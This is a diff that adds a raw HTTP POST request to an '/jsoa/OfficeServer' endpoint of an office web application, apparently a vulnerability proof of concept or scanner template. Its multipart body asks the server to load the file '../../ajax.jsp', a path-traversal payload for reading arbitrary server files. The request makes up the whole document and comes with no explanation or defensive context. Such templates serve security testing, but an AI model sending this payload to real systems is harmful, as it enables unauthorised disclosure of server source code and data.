@@ -1,0 +1,13 @@
+POST /jsoa/OfficeServer?isAjaxDownloadTemplate=false HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/71.0.3578.98 Safari/537.36
+Content-Length: 218
+Content-Type: multipart/form-data; boundary=------------------------vdildsrhhnsidbwazmoi
+Cookie: 
+Accept-Encoding: gzip
+
+--------------------------vdildsrhhnsidbwazmoi
+Content-Disposition: form-data; name="wswte"
+
+{"OPTION":"LOADFILE","viewDocHistory":"1","FILENAME":"../../ajax.jsp"}
+--------------------------vdildsrhhnsidbwazmoi--
